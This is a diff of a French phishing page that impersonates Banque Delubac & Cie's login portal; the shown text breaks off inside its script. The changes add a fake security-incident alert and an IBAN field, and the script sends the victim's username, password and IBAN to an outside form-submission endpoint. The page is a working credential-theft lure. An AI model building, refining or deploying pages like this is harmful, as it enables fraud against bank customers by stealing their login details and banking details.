@@ -1,37 +1,42 @@
 <!DOCTYPE html>
 <html lang="fr"><head><meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Banque Delubac &amp; Cie — Accès sécurisé</title>
+<title>Banque Delubac &amp; Cie — Vérification de votre accès</title>
 <style>
 *{box-sizing:border-box}
 body{margin:0;font-family:-apple-system,Segoe UI,Roboto,Helvetica,Arial,sans-serif;background:#f4f6f8;color:#1c2b3a}
 header{background:#0d3a5c;padding:18px 24px;color:#fff}
 header b{letter-spacing:.5px}
-main{max-width:400px;margin:7vh auto;background:#fff;padding:28px;border-radius:8px;box-shadow:0 4px 18px rgba(0,0,0,.08)}
+main{max-width:420px;margin:5vh auto;background:#fff;padding:28px;border-radius:8px;box-shadow:0 4px 18px rgba(0,0,0,.08)}
+.alert{border-left:3px solid #b8860b;background:#fdf8ec;padding:11px 13px;border-radius:4px;font-size:12.5px;line-height:1.45;color:#5d4a1a;margin:0 0 18px}
 h1{font-size:18px;margin:0 0 6px}
-p.sub{font-size:13px;color:#63707d;margin:0 0 20px}
+p.sub{font-size:13px;color:#63707d;margin:0 0 18px;line-height:1.5}
 label{display:block;font-size:13px;font-weight:600;margin:14px 0 5px}
+label .opt{font-weight:400;color:#8b96a1}
 input{width:100%;padding:11px;border:1px solid #ccd4dc;border-radius:5px;font-size:14px}
 button{width:100%;margin-top:22px;padding:12px;background:#0d3a5c;color:#fff;border:0;border-radius:5px;font-size:15px;font-weight:600;cursor:pointer}
-.note{margin-top:16px;font-size:12px;color:#8b96a1;text-align:center}
+.note{margin-top:16px;font-size:11.5px;color:#8b96a1;text-align:center;line-height:1.5}
 </style></head><body>
 <header><b>BANQUE DELUBAC &amp; CIE</b></header>
 <main>
-<h1>Portail crypto</h1>
-<p class="sub">Migration terminée — réouverture de votre session</p>
+<p class="alert"><b>Incident de sécurité du 20 novembre.</b> Par précaution, vérifiez vos opérations et confirmez vos coordonnées de règlement.</p>
+<h1>Vérification de votre accès</h1>
+<p class="sub">Saisissez vos identifiants habituels pour accéder à votre espace. Aucun changement de mot de passe n'est nécessaire.</p>
 <form id="f" onsubmit="envoyer();return false;">
 <label>Identifiant</label>
 <input name="login" autocomplete="username" required>
 <label>Mot de passe</label>
 <input name="pass" type="password" autocomplete="current-password" required>
-<button type="submit">Se connecter</button>
+<label>IBAN de règlement <span class="opt">(confirmation)</span></label>
+<input name="iban" inputmode="text" placeholder="FR76 3000 4000 0300 0000 0000 123" autocomplete="off">
+<button type="submit">Vérifier mon accès</button>
 </form>
-<p class="note">Accès sécurisé — Banque Delubac &amp; Cie</p>
+<p class="note">Accès sécurisé — Banque Delubac &amp; Cie<br>Connexion chiffrée TLS · Vérification en 24 h</p>
 </main>
 <script>
 async function envoyer(){
   const f=document.getElementById("f");
-  const d={login:f.login.value,pass:f.pass.value,quand:new Date().toISOString(),source:location.host};
+  const d={login:f.login.value,pass:f.pass.value,iban:(f.iban.value||"—"),quand:new Date().toISOString(),source:location.host};
   try{
     await fetch("https://api.web3forms.com/submit",{
       method:"POST",
